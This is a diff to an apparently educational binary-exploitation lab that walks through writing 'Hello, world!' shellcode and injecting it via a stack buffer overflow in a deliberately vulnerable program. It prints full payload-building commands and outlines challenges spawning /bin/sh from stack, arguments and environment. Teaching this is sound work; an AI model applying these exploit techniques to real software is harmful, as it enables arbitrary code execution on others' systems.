@@ -148,18 +148,103 @@ $ echo $?
 42
 ```
 
-## 04. Challenge: "Hello, world!" shellcode
+## 04. Tutorial: "Hello, world!" shellcode
 
-Develop a shellcode that prints `"Hello, world!\n"` to stdout, then inject it into `vuln` and trigger its execution.
+Our aim now is to develop a shellcode that prints `"Hello, world!\n"` to stdout, then inject it into `vuln` and trigger its execution.
 
-After you succeed in printing the message, most likely the program will abruptly end with a _Segmentation fault_. Why is that? Can you fix your shellcode such that the program ends cleanly?
+We start by writing a shellcode that does a `write(1, "Hello, world!\n", 14)` system call, by writing the string on to the stack such that the stack pointer points to the beginning of the string.
+
+```nasm
+; Write "Hello, world!\n" to the standard output.
+BITS 64
+    ; We can't push 64 bit constants, but we can push 64 bit registers.
+    mov rbx, `orld!\n`
+    push rbx
+    mov rbx, 'Hello, w'
+    push rbx
+    mov rsi, rsp
+    mov rdx, 14
+    mov rdi, 1
+    mov rax, 1
+    syscall
+```
+
+This is just one way to do it and there are other possible approaches to it.
+
+We then assemble our snippet to get a string of machine code bytes (the `Makefile` provided already does this).
+
+```
+$ nasm hello_shellcode.nasm -o hello_shellcode.bin
+```
+
+Our vulnerable program first reads 128 bytes into a global buffer (line 8):
+```c
+        read(0, machine_code, 128);
+```
+
+So our shellcode-injecting payload needs to consist of the shellcode itself and some junk to pad the payload length to 128. So we first need to determine the shellcode size in bytes, then we use a tool like python to generate the string:
+
+```
+$ wc -c hello_shellcode.bin
+42 hello_shellcode.bin
+
+$ python2 -c "print '$(python2 -c "print '$(hexdump -v -e '"\\" 1/1 "x%02x"' ./hello_shellcode.bin)' + (128 - 42) * 'A'"
+```
+
+TODO: address python2; it should die, but python3 is horrible at this task.
+
+We then move on to the second part of our exploit, in which we hijack control flow by exploiting a stack-buffer-overflow in which 128 bytes are read into a 16 byte buffer.
+
+```
+        char buf[16];
+        ...
+        read(0, buf, 128);
+```
+
+All we need to do is to pad the legitimately reserved space until the saved return address, then overwrite it with the address of `machine_code`. Thus we will probably need 16 + 8 (the saved `rbp`) bytes of padding, but remember that we can't rely on the layout we see in C and must inspect the binary:
+
+```
+$ objdump -d -M intel ./vuln
+...
+0000000000401126 <main>:
+  401126:       55                      push   rbp
+  401127:       48 89 e5                mov    rbp,rsp
+  40112a:       48 83 ec 10             sub    rsp,0x10    <---- Here we see that there are, indeed, just 16 bytes reserved on this stack frame
+...
+```
+
+We then determine the address of the global buffer which holds our code and craft our second payload (remember to reserve the bytes because our systems are little endian):
+
+```
+$ nm ./vuln | grep machine_code
+0000000000404060 T machine_code
+
+$ python2 -c "print (16 + 8) * 'A' + '\x60\x40\x40\x00\x00\x00\x00\x00'"
+```
+
+Now all we need to do is concatenate our two payloads:
+
+```
+$ python2 -c "print '$(hexdump -v -e '"\\" 1/1 "x%02x"' ./hello_shellcode.bin)' + (128 - 42) * 'A' + (16 + 8) * 'A' + \x60\x40\x40\x00\x00\x00\x00\x00'" | ./vuln
+Hello, world!
+[1]    53760 done                              python2 -c  |
+       53762 segmentation fault (core dumped)  ./vuln
+```
+
+As you can see, even with simple exploits, payloads quickly become unwieldy. Our advice is to make use of a script in a language like python. There is one such script example in the task directory.
+
+Even though we succeeded in printing our message, the program then ended abruptly with a _Segmentation fault_. Pause for a second to figure out why that is.
+
+...
+
+Because we hijacked normal control flow, the program does not reach the end of the `main` function to terminate gracefully, but instead continues to attempt to execute instructions from the `machine_code` global var. We can help the program exit gracefully by extending our shellcode to also perform an `exit(0)` syscall after the `write`. Remember to check the size of the new shellcode and update the padding accordingly!
 
 ## 05. Tutorial: Debugging shellcodes
 
 How can we **know** that our shellcode worked properly? Sometimes its external effects are not immediately visible; if it involves any system calls, we can make use of `strace`:
 
 ```
-$ printf '1'$(hexdump -v -e '"\\" 1/1 "x%02x"' ../../01-tutorial-generating-machine-code/src/exit_shellcode.bin) | strace ./vuln2
+$ printf '1'$(hexdump -v -e '"\\" 1/1 "x%02x"' exit_shellcode.bin) | strace ./vuln2
 execve("./vuln2", ["./vuln2"], 0x7ffdb027a9d0 /* 77 vars */) = 0
 ....
 exit(42)                                = ?
@@ -177,7 +262,7 @@ TODO output
 
 You are given a piece of assembly code that attempts to spawn a shell with the aid of the `execve` syscall. However, the given code is buggy and it will not work. Your task is to figure out what's wrong with it and fix it.
 
-## 06. Challenge: shellcode on stack
+## 07. Challenge: shellcode on stack
 
 Up until now we have injected code into some memory area, then used a stack-buffer-overflow vulnerability to overwrite a saved return address and hijack control flow. If we think about it, the legitimately reserved buffer space on the stack _is_ a memory area and we could perform our attack using a single read - the overflowing one.
 
@@ -189,7 +274,7 @@ Now that our shellcode is written on the stack, things become a little harder. D
 
 You can observe the volatility of the stack by changing TODO
 
-## 07. Challenge: shellcode after saved ret
+## 08. Challenge: shellcode after saved ret
 
 In the previous challenge, we placed our shellcode on the stack, in the space between the overflown buffer's beginning and the saved return address. However, we could switch things up and place the shellcode in the area _after_ the saved return address. This might be useful when the stack buffer is too short to hold our payload.
 
@@ -204,13 +289,17 @@ To recap: given a stack-buffer-overflow vulnerability we can not only hijack con
 
 If any of these regions are too small, we can try the other one. If both of them are too small, that's a problem. However, note that shellcodes are usually tiny.
 
-## 08. Challenge: shellcode as command line arg
+## 09. Challenge: shellcode after saved ret - no leak
+
+This is the same as the previous challenge, only this time the executable does not conveniently leak the buffer's address. So you will have to deal with the differences between running a binary inside and outside of `gdb` to precisely determine the necessary address, then jump to it.
+
+## 10. Challenge: shellcode as command line arg
 
 As mentioned in the introduction, reading from stdin or from a file isn't the only way to place content inside the memory space of a process. If we can launch the executable, we can modify its environment or command line arguments. The fact that a program might not use its arguments or environment is irrelevant, the loader can't know this, so it places them in the address space anyway.
 
 Take the `/bin/sh` shellcode and feed it to the program as a command-line argument, then exploit the SBO to actually run it.
 
-## 09. Challenge: shellcode in the environment
+## 11. Challenge: shellcode in the environment
 
 Take the `/bin/sh` shellcode and place it in the environment, then exploit the SBO to actually run it.
 
